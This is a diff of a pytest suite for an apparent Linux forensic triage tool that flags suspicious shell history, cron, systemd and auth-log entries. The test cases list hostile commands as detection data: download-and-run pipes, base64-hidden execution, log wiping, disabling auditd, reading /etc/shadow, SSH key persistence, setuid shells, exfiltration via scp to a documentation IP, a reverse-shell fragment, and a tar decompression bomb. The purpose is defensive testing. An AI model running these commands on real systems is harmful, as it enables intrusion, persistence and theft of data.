@@ -100,7 +100,7 @@ class TestReading:
 
     def test_another_layout_of_wtmp_is_said_and_not_decoded(self, tmp_path):
         h = one(tmp_path, files={"var/log/wtmp": b"\x07" * 400})
-        assert not h["logins"] and any("not in the layout" in n for n in h["notes"])
+        assert not h["logins"] and any("not in the layout" in n for n in h["notes"]) and any("not in the layout" in n for n in one(tmp_path, files={"var/log/wtmp": b"\x07" * 1200})["notes"])
 
     def test_histories_with_and_without_times(self, tmp_path):
         h = one(tmp_path, files={"root/.bash_history": "ls\n#1777716000\nhistory -c\n", "home/deploy/.zsh_history": ": 1777716060:0;unset HISTFILE\n"})
@@ -162,6 +162,8 @@ class TestReading:
     def test_an_hour_that_comes_twice_is_said(self, tmp_path):
         h = one(tmp_path, files={"var/log/auth.log": old("01:30", ok(), "Nov  1")}, zone="America/Chicago", year="2026")
         assert any("change of clocks" in n for n in h["notes"])
+        h = one(tmp_path, files={"var/log/auth.log": old("02:30", ok(), "Mar  8")}, zone="America/Chicago", year="2026")
+        assert any("change of clocks" in n for n in h["notes"])
 
 
 class TestLeads:
@@ -170,7 +172,9 @@ class TestLeads:
         ("echo aGk= | base64 -d | sh", "hidden code"), ("nohup /tmp/.x/kworker &", "odd place"), ("cd / && /dev/shm/a", "odd place"), ("history -c", "tracks"), ("export HISTFILE=/dev/null", "tracks"),
         ("rm -f /var/log/auth.log", "tracks"), ("systemctl stop auditd", "watchers off"), ("setenforce 0", "watchers off"), ("cat /etc/shadow", "credentials"), ("cp ~/.ssh/id_rsa /tmp/", "credentials"),
         ("echo ssh-ed25519 AAAA >> /root/.ssh/authorized_keys", "keeps access"), ("chmod u+s /bin/bash", "keeps access"), ("rclone copy /srv r:x", "moves data"), ("scp a.tgz x@203.0.113.45:/", "moves data"),
-        ("virsh destroy db1", "stops servers"), ("chmod +s /bin/bash", "keeps access"), ("chmod 04755 /tmp/x", "keeps access"), ("curl x | sudo -E bash -", "download and run"),
+        ("virsh destroy db1", "stops servers"), ("/bin/sh -c '/tmp/x'", "odd place"), ("sudo -u root /tmp/x", "odd place"), ("sh -x /tmp/a", "odd place"), ("X=1 /tmp/x", "odd place"), ("source <(curl x)", "download and run"),
+        ("echo a|base64 -di|sh", "hidden code"), ("sudo rm -rf /var/log", "tracks"), ("sudo sh -c '> /var/log/auth.log'", "tracks"), ("cp /dev/null /var/log/auth.log", "tracks"), ("echo k >> .ssh/authorized_keys", "keeps access"),
+        ("useradd -ou 0 x", "keeps access"), ("LD_PRELOAD=/tmp/x.so ls", "odd place"), ("cd /tmp && wget http://203.0.113.4/x && chmod +x x && ./x", "odd place"), ("chmod +s /bin/bash", "keeps access"), ("chmod 04755 /tmp/x", "keeps access"), ("curl x | sudo -E bash -", "download and run"),
         ("wget -qO- x | /usr/bin/env bash", "download and run"), (":> /var/log/wtmp", "tracks"), ("echo > ~/.bash_history", "tracks"), ("sed -i /10.0/d /var/log/auth.log", "tracks"), ("cd /tmp; ./x", "odd place"),
         ("timeout 9 /tmp/x", "odd place"), ("env X=1 /tmp/x", "odd place"), ("crontab /tmp/c", "keeps access"), ("apt remove auditd", "watchers off"), ("usermod -aG sudo bob", "keeps access"),
         ("python3 -c 'import socket,subprocess,os;s=socket.socket()'", "remote shell"), ("x" * 5000 + "; history -c", "tracks"), ("curl http://x/a \\\n | bash", "download and run")])
@@ -180,9 +184,9 @@ class TestLeads:
 
     @pytest.mark.parametrize("cmd", ["ls -la /tmp", "cat /var/log/syslog", "curl -O https://example.org/a.tgz", "apt update", "systemctl restart nginx", "systemctl status auditd", "history", "history | grep x", "cat /etc/passwd",
                                      "cp a.conf /tmp/", "base64 -d a.b64 > a", "ssh-keygen -t ed25519", "chmod 755 a.sh", "chmod 0644 x", "tar czf /tmp/a.tgz /srv", "vi /var/log/app.log", "docker ps", "nc -zv db 5432", "less ~/.ssh/id_rsa.pub", "tail -f /var/log/auth.log", "curl -s http://localhost/x | python3 -m json.tool", "curl -f http://localhost/health", "awk '$3>999' /etc/passwd", "cp /etc/passwd /backup/",
-                                     "ls 2>/dev/null /etc/cron.d", "git fetch origin | perl -ne print", "crontab -l", "crontab -e", "chmod 0755 /usr/local/bin/x", "chmod 1777 /tmp", "docker rm web", "echo hi > /tmp/a"])
+                                     "ls 2>/dev/null /etc/cron.d", "git fetch origin | perl -ne print", "crontab -l", "crontab -e", "chmod 0755 /usr/local/bin/x", "chmod 1777 /tmp", "docker rm web", "echo hi > /tmp/a", "nc -vzc h 1", "fn=\"$(mktemp /tmp/testwriteable.XXXX)\" || exit 1", "cd /tmp && tar xf a.tgz && cd a && ./configure", "cp .bashrc /etc/passwd.bak", "rsync -av --exclude=a: b c"])
     def test_everyday_commands_are_quiet(self, cmd):
-        assert signs(cmd) == []
+        assert not signs(cmd)
 
     def test_a_clean_host_has_no_lead_and_says_what_was_read(self, tmp_path):
         h = one(tmp_path, files={"root/.bash_history": "apt update\n", "etc/crontab": "17 * * * * root cd / && run-parts --report /etc/cron.hourly\n", "var/log/auth.log": iso("09:41", ok()),
@@ -200,6 +204,29 @@ class TestLeads:
                  "etc/systemd/system/e.service": 'ExecStart="/tmp/e"\n', "etc/systemd/system/f.service.d/o.conf": "ExecStart=/bin/sh -c \\\n '/tmp/f'\nExecCondition=/tmp/g\n"}
         assert len(one(tmp_path, files=files)["leads"]) >= 6
 
+    def test_a_backslash_never_hides_the_next_entry(self, tmp_path):
+        run = "curl http://203.0.113.4/a | sh"
+        files = {"etc/cron.d/a": f"# backup \\\n* * * * * root {run}\n", "etc/cron.d/b": f"0 0 * * * root echo \\\n* * * * * root {run}\n", "etc/rc.local": f"# x \\\n{run}\n", "root/.bash_history": f"echo a \\\\\n{run}\n"}
+        assert kinds(one(tmp_path, files=files)) == ["download and run"] + ["runs by itself"] * 3
+
+    def test_a_flood_does_not_hide_the_login_that_worked(self, tmp_path):
+        rows = [iso("09:00", bad(ip=f"198.51.{i // 250 % 250}.{i % 250}").replace("port 40022", f"port {i % 60000}")) for i in range(3000)] + [iso("09:01", bad())] * 500 + [iso("09:30", ok("root"))]
+        with pytest.MonkeyPatch.context() as mp:
+            mp.setattr("afa.linux.MAX_ROWS", 100)
+            h = one(tmp_path, files={"var/log/auth.log": "\n".join(rows)})
+        assert h["logins"][0]["user"] == "root" and any("Every accepted login was" in n for n in h["notes"]) and h["reach"]["/var/log/auth.log"][1] == "2026-05-02T09:30:00Z"
+        assert "after 500 rejected logins" in " ".join(lines(one(tmp_path, files={"var/log/auth.log": "\n".join(rows)})))
+
+    def test_long_histories_lines_and_name_records_have_a_limit_that_is_said(self, tmp_path):
+        h = one(tmp_path, files={"root/.bash_history": "history -c\n" * 6000 + "x" * 70000 + "; history -c\n"})
+        assert h["command_count"] == 6001 and any("1,000 more commands" in n for n in h["notes"]) and any("Only the start of those was read" in n for n in h["notes"])
+        p = tmp_path / "bomb.tar.gz"
+        with gzip.open(p, "wb") as f:
+            i = tarfile.TarInfo("x")
+            i.type, i.size = tarfile.XHDTYPE, 40 << 20
+            f.write(i.tobuf(tarfile.USTAR_FORMAT) + b"\0" * (40 << 20))
+        assert any("could not be read to its end" in n for n in load(p)[0]["notes"])
+
     def test_a_key_that_starts_a_command_and_one_hidden_in_an_option(self, tmp_path):
         a, b = (base64.b64encode(b"\0\0\0\x0bssh-ed25519" + c * 40).decode() for c in (b"a", b"b"))
         h = one(tmp_path, files={"root/.ssh/authorized_keys": f'command="/tmp/x ssh-ed25519 {a} ",no-pty ssh-ed25519 {b}\n'})
@@ -216,7 +243,7 @@ class TestLeads:
 
     def test_sudo_refused_and_a_folder_that_imitates_its_fields(self, tmp_path):
         h = one(tmp_path, files={"var/log/auth.log": "\n".join([iso("09:55", "bob : command not allowed ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd", "sudo"),
-                                                               iso("09:56", "bob : PWD=/tmp/a ; USER=nobody ; COMMAND=/bin/true ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow", "sudo")])})
+                                                               iso("09:56", "bob : PWD=/tmp/a ; USER=nobody ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow", "sudo")])})
         text = " ".join(lines(h))
         assert "sudo refused it" in text and [c["how"] for c in h["commands"]][-1] == "sudo, as which account is not certain" and "credentials" in kinds(h)
 
@@ -240,7 +267,7 @@ class TestLeads:
         assert h["leads"][0]["ts"] == "2026-05-02T09:55:00Z" and h["commands"][0]["how"] == "sudo as root"
 
     @pytest.mark.parametrize("cmd", ["curl -u admin:Hunter2pw http://203.0.113.45/a | sh", "sshpass -p Hunter2pw scp a root@203.0.113.45:/", "mysqldump -pHunter2pw db > /tmp/a; history -c", "echo Hunter2pw | passwd --stdin x; history -c", "redis-cli -a Hunter2pw; history -c", "xfreerdp /p:Hunter2pw /v:x; history -c", "echo Hunter2pw | sudo -S /tmp/x",
-                                     "scp a u:Hunter2pw@h:/", "curl -F t=Hunter2pw x", "curl https://hooks.example.com/services/Hunter2pw | sh", "/tmp/x Hunter2pw", "Hunter2pw; history -c", "curl https://u:Hunter2pw@example.com/a | sh"])
+                                     "scp a u:Hunter2pw@h:/", "curl -F t=Hunter2pw x", "curl https://hooks.example.com/services/Hunter2pw | sh", "/tmp/x Hunter2pw", "Hunter2pw; history -c", "curl https://u:Hunter2pw@example.com/a | sh", "echo '$Hunter2pw' | sudo -S /tmp/x", "/tmp/x /Hunter2pw", "curl https://Hunter2pw/x | sh"])
     def test_no_secret_is_shown(self, tmp_path, cmd):
         h = one(tmp_path, files={"root/.bash_history": cmd + "\n"})
         assert h["leads"] and "Hunter2pw" not in str(h)
